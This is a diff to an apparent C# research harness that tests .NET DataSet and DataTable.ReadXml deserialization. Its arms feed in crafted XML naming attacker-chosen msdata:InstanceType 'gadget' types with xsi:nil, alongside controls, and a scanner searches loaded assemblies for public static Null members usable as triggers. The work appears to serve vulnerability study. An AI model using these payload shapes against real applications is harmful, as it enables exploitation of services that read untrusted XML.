@@ -95,6 +95,16 @@ public static class Program
         return "<NewDataSet>" + schema + dataFragment + "</NewDataSet>";
     }
 
+    private static Func<string, DataSet> Reader(Func<DataSet> make)
+    {
+        return xml =>
+        {
+            DataSet ds = make();
+            ds.ReadXml(new StringReader(xml));
+            return ds;
+        };
+    }
+
     private static IEnumerable<object?> DsValues(DataSet ds)
     {
         foreach (DataTable t in ds.Tables)
@@ -145,7 +155,7 @@ public static class Program
         };
     }
 
-    private static void RunArm<T>(string name, string note, string xml, Func<T> read, Func<T, IEnumerable<object?>> values)
+    private static void RunArm<T>(string name, string note, string xml, Func<string, T> read, Func<T, IEnumerable<object?>> values)
     {
         string basePath = Path.Combine(s_baseDir, name);
         Directory.CreateDirectory(basePath);
@@ -167,7 +177,7 @@ public static class Program
         var sum = new ReadSummary { LoadedBefore = loadedBefore };
         try
         {
-            T result = read();
+            T result = read(xml);
             Console.WriteLine("  READXML=OK");
             sum.Ok = true;
             foreach (object? v in values(result))
@@ -229,11 +239,11 @@ public static class Program
             Console.WriteLine("[DATATABLE SHAPE] regex did not substitute the row value");
         RunArm("K", "DataTable.ReadXml + existing object column + xsi:nil + gadget",
             payload,
-            () =>
+            xml =>
             {
                 var t = new DataTable("T");
                 t.Columns.Add(new DataColumn("C", typeof(object)));
-                t.ReadXml(new StringReader(payload));
+                t.ReadXml(new StringReader(xml));
                 return t;
             },
             t => t.Rows.Cast<DataRow>().SelectMany(r => r.ItemArray));
@@ -245,48 +255,48 @@ public static class Program
         {
             case "A":
                 RunArm("A", "object column + xsi:nil=true + attacker msdata:InstanceType (gadget)",
-                    ObjXml(GadgetAqn, nil: true), () => ObjectDataSet(), DsValues);
+                    ObjXml(GadgetAqn, nil: true), Reader(ObjectDataSet), DsValues);
                 break;
             case "B":
                 RunArm("B", "object column + xsi:nil=false + same attacker msdata:InstanceType (TypeLimiter control)",
-                    ObjXml(GadgetAqn, nil: false), () => ObjectDataSet(), DsValues);
+                    ObjXml(GadgetAqn, nil: false), Reader(ObjectDataSet), DsValues);
                 break;
             case "C":
                 RunArm("C", "object column + xsi:nil=true + unknown assembly type name (negative control)",
-                    ObjXml(UnknownAqn, nil: true), () => ObjectDataSet(), DsValues);
+                    ObjXml(UnknownAqn, nil: true), Reader(ObjectDataSet), DsValues);
                 break;
             case "D":
                 RunArm("D", "object column + xsi:nil=true + existing type with no static Null (negative control)",
-                    ObjXml(StringAqn, nil: true), () => ObjectDataSet(), DsValues);
+                    ObjXml(StringAqn, nil: true), Reader(ObjectDataSet), DsValues);
                 break;
             case "E":
                 RunArm("E", "declared legitimate custom column + xsi:nil=true + own type (positive control)",
-                    ObjXml(LegitAqn, nil: true), () => LegitDataSet(), DsValues);
+                    ObjXml(LegitAqn, nil: true), Reader(LegitDataSet), DsValues);
                 break;
             case "F":
                 RunArm("F", "empty DataSet + self-contained inline schema (object column) + xsi:nil + gadget",
                     InlineSchemaWithData($"<T><C xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:msdata=\"urn:schemas-microsoft-com:xml-msdata\" xsi:nil=\"true\" msdata:InstanceType=\"{GadgetAqn}\" /></T>"),
-                    () => new DataSet(), DsValues);
+                    Reader(() => new DataSet()), DsValues);
                 break;
             case "G":
                 RunArm("G", "empty DataSet + self-contained inline schema + non-nil gadget (TypeLimiter control)",
                     InlineSchemaWithData($"<T><C xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:msdata=\"urn:schemas-microsoft-com:xml-msdata\" msdata:InstanceType=\"{GadgetAqn}\">x</C></T>"),
-                    () => new DataSet(), DsValues);
+                    Reader(() => new DataSet()), DsValues);
                 break;
             case "H":
                 RunArm("H", "declared legitimate custom column + xsi:nil=true + arbitrary non-declared gadget type",
-                    ObjXml(GadgetAqn, nil: true), () => LegitDataSet(), DsValues);
+                    ObjXml(GadgetAqn, nil: true), Reader(LegitDataSet), DsValues);
                 break;
             case "I":
                 RunArm("I", "empty DataSet + portable inline schema (msdata:DataType=System.Object) + xsi:nil + gadget",
                     InlineSchemaWithData($"<T><C xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:msdata=\"urn:schemas-microsoft-com:xml-msdata\" xsi:nil=\"true\" msdata:InstanceType=\"{GadgetAqn}\" /></T>", SimpleSchema),
-                    () => new DataSet(), DsValues);
+                    Reader(() => new DataSet()), DsValues);
                 break;
             case "J":
                 {
                     string gadgetSchema = SimpleSchema.Replace("msdata:DataType=\"System.Object\"", $"msdata:DataType=\"{GadgetAqn}\"");
                     RunArm("J", "empty DataSet + inline schema declaring attacker gadget as column DataType (TypeLimiter schema control)",
-                        InlineSchemaWithData("<T><C /></T>", gadgetSchema), () => new DataSet(), DsValues);
+                        InlineSchemaWithData("<T><C /></T>", gadgetSchema), Reader(() => new DataSet()), DsValues);
                     break;
                 }
             case "K":
@@ -294,15 +304,15 @@ public static class Program
                 break;
             case "L":
                 RunArm("L", "object column + xsi:nil=true + stock System.IO.Stream public static Null field (inert stock member access)",
-                    ObjXml(StreamAqn, nil: true), () => ObjectDataSet(), DsValues);
+                    ObjXml(StreamAqn, nil: true), Reader(ObjectDataSet), DsValues);
                 break;
             case "M":
                 RunArm("M", "object column + xsi:nil=true + stock enum UniversalTagNumber.Null (inert stock enum constant)",
-                    ObjXml(EnumAqn, nil: true), () => ObjectDataSet(), DsValues);
+                    ObjXml(EnumAqn, nil: true), Reader(ObjectDataSet), DsValues);
                 break;
             case "N":
                 RunArm("N", "object column + msdata:InstanceType=Type sentinel (Type handle, no activation)",
-                    ObjXml(TypeSentinel, nil: false, text: StringAqn), () => ObjectDataSet(), DsValues);
+                    ObjXml(TypeSentinel, nil: false, text: StringAqn), Reader(ObjectDataSet), DsValues);
                 break;
             default:
                 Console.Error.WriteLine($"unknown arm '{arm}'");
@@ -333,16 +343,44 @@ public static class Program
         string[] paths = tpa.Split(Path.PathSeparator, StringSplitOptions.RemoveEmptyEntries);
         int loaded = 0, failures = 0, typesCount = 0, nullTotal = 0, nonEnum = 0, enumCount = 0;
         int selfExcluded = 0, moduleInits = 0;
+        var seenNames = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
+        var loadedByName = new Dictionary<string, Assembly>(StringComparer.OrdinalIgnoreCase);
+        foreach (Assembly a in AppDomain.CurrentDomain.GetAssemblies())
+        {
+            string? n0 = a.GetName().Name;
+            if (n0 is not null && !loadedByName.ContainsKey(n0)) loadedByName[n0] = a;
+        }
         foreach (string path in paths)
         {
             if (!File.Exists(path)) continue;
+            string simple = Path.GetFileNameWithoutExtension(path);
+            if (!seenNames.Add(simple)) continue;
             Assembly asm;
-            try { asm = Assembly.LoadFrom(path); }
-            catch (Exception ex)
+            if (loadedByName.TryGetValue(simple, out Assembly? existing))
             {
-                failures++;
-                Console.WriteLine($"LOADFAIL\t{path}\t{ex.GetType().Name}: {ex.Message}");
-                continue;
+                asm = existing;
+            }
+            else
+            {
+                try
+                {
+                    asm = Assembly.LoadFrom(path);
+                    loadedByName[simple] = asm;
+                }
+                catch (Exception ex)
+                {
+                    try
+                    {
+                        asm = Assembly.Load(new AssemblyName(simple));
+                        loadedByName[simple] = asm;
+                    }
+                    catch (Exception ex2)
+                    {
+                        failures++;
+                        Console.WriteLine($"LOADFAIL\t{path}\t{ex.GetType().Name}: {ex.Message}\tFALLBACK {ex2.GetType().Name}: {ex2.Message}");
+                        continue;
+                    }
+                }
             }
             loaded++;
             string asmName = asm.GetName().Name ?? "";
@@ -471,7 +509,7 @@ public static class Program
                         FieldDefinition fd = r.GetFieldDefinition(fh);
                         if (r.GetString(fd.Name) != "Null") continue;
                         FieldAttributes fa = fd.Attributes;
-                        if ((fa & FieldAttributes.Public) != 0 && (fa & FieldAttributes.Static) != 0)
+                        if (((fa & FieldAttributes.FieldAccessMask) == FieldAttributes.Public) && (fa & FieldAttributes.Static) != 0)
                         {
                             candidates++;
                             string kind = (fa & FieldAttributes.Literal) != 0 ? "FIELD_LITERAL" : "FIELD_STATIC";
@@ -484,7 +522,7 @@ public static class Program
                         MethodDefinition md = r.GetMethodDefinition(mh);
                         string mname = r.GetString(md.Name);
                         MethodAttributes ma = md.Attributes;
-                        if (mname == "get_Null" && (ma & MethodAttributes.Public) != 0 && (ma & MethodAttributes.Static) != 0)
+                        if (mname == "get_Null" && ((ma & MethodAttributes.MemberAccessMask) == MethodAttributes.Public) && (ma & MethodAttributes.Static) != 0)
                         {
                             candidates++;
                             Console.WriteLine($"NULLMEMBER\t{label}\t{rel}\t{typeName}\tPROP_GETTER\tHAS_CCTOR={hasCctor}");
